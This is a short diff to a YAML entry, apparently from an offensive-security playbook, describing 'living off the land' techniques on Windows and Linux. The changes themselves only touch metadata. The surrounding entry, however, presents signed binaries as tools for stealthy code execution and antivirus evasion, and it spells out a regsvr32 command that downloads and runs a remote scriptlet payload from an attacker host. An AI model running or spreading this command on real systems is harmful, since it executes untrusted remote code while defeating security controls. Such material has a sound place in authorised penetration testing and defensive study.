@@ -1,5 +1,6 @@
 id: lolbas-gtfobins
 title: Living Off The Land (LOLBAS & GTFOBins)
+kind: service
 category: privesc
 description: Fast reference for weaponizing native signed operating system binaries on Windows (LOLBAS) and Linux (GTFOBins) for file transfers, proxying, and stealthy code execution.
 triggers: {}
@@ -12,7 +13,7 @@ tags:
 techniques:
   - id: lolbas-win-execution
     title: Windows Signed Binary Code Execution (Regsvr32 / Mshta)
-    phase: exploitation
+    phase: foothold
     purpose: Execute remote payloads using Microsoft-signed binaries to evade application whitelisting and Antivirus inspection.
     commands:
       - cmd: regsvr32.exe /s /n /u /i:http://{{LHOST|10.10.14.2}}:8000/payload.sct scrobj.dll
